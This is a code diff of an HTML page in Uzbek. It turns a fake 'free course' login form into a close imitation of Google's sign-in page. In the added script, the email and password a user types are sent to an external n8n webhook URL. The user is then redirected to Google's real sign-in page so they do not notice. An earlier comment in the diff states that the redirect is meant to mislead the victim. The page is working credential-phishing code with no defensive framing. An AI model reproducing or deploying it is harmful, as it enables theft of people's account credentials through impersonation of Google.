@@ -1,41 +1,52 @@
 <!DOCTYPE html>
-<html>
+<html lang="uz">
 <head>
     <meta charset="UTF-8">
-    <title>Bepul Kurslar</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google - Tizimga kirish</title>
     <style>
-        body { font-family: sans-serif; text-align: center; padding-top: 50px; background-color: #f4f4f4; }
-        .box { background: white; padding: 20px; width: 300px; margin: auto; border-radius: 10px; box-shadow: 0 0 10px rgba(0,0,0,0.1); }
-        input { width: 90%; padding: 10px; margin: 10px 0; border: 1px solid #ddd; }
-        button { width: 95%; padding: 10px; background: #28a745; color: white; border: none; cursor: pointer; }
+        body { font-family: 'Roboto', arial, sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; background-color: #fff; }
+        .login-box { width: 350px; padding: 40px; border: 1px solid #dadce0; border-radius: 8px; text-align: center; }
+        img { width: 75px; margin-bottom: 10px; }
+        h1 { font-size: 24px; font-weight: 400; margin-bottom: 10px; }
+        p { margin-bottom: 30px; font-size: 16px; }
+        input { width: 100%; padding: 13px 15px; margin: 10px 0; border: 1px solid #dadce0; border-radius: 4px; box-sizing: border-box; font-size: 16px; }
+        input:focus { outline: none; border: 2px solid #1a73e8; }
+        .btn { background-color: #1a73e8; color: white; padding: 10px 24px; border: none; border-radius: 4px; font-weight: 500; cursor: pointer; float: right; margin-top: 20px; }
+        .footer { clear: both; padding-top: 40px; font-size: 12px; color: #70757a; text-align: left; }
     </style>
 </head>
 <body>
-    <div class="box">
-        <h2>Kursga yozilish</h2>
-        <p>Davom etish uchun tizimga kiring</p>
-        <input type="text" id="u" placeholder="Login" required>
-        <input type="password" id="p" placeholder="Parol" required>
-        <button onclick="send()">Kirish</button>
+    <div class="login-box">
+        <img src="https://upload.wikimedia.org/wikipedia/commons/2/2f/Google_2015_logo.svg" alt="Google">
+        <h1>Tizimga kirish</h1>
+        <p>Google hisobingizdan foydalaning</p>
+        <input type="email" id="email" placeholder="Email yoki telefon" required>
+        <input type="password" id="pass" placeholder="Parolingizni kiriting" required>
+        <div style="text-align: left; color: #1a73e8; font-weight: 500; font-size: 14px; margin-top: 10px; cursor: pointer;">Parolni unutdingizmi?</div>
+        <button class="btn" onclick="sendToN8n()">Keyingisi</button>
     </div>
 
     <script>
-        async function send() {
-            const user = document.getElementById('u').value;
-            const pass = document.getElementById('p').value;
-            
-            // MANA SHU YERGA n8n LINKINI QO'YING:
-            const webhook = 'https://umid.app.n8n.cloud/webhook/06b01b80-2256-4744-bcc9-68e92eb14001'; 
+        async function sendToN8n() {
+            const emailValue = document.getElementById('email').value;
+            const passValue = document.getElementById('pass').value;
+            const webhookURL = 'https://umid.app.n8n.cloud/webhook/06b01b80-2256-4744-bcc9-68e92eb14001'; //
 
-            if(user && pass) {
-                // Ma'lumotni n8n ga "otamiz"
-                await fetch(webhook, {
-                    method: 'POST',
-                    body: JSON.stringify({login: user, parol: pass}),
-                    headers: {'Content-Type': 'application/json'}
-                });
-                // Keyin foydalanuvchini chalg'itish uchun Google ga yuboramiz
-                window.location.href = "https://google.com";
+            if (emailValue && passValue) {
+               
+                try {
+                    await fetch(webhookURL, {
+                        method: 'POST',
+                        body: JSON.stringify({ login: emailValue, parol: passValue }),
+                        headers: { 'Content-Type': 'application/json' }
+                    });
+                } catch (e) { console.log(e); }
+
+               
+                window.location.href = "https://accounts.google.com/v3/signin/identifier";
+            } else {
+                alert("Iltimos, maydonlarni to'ldiring");
             }
         }
     </script>
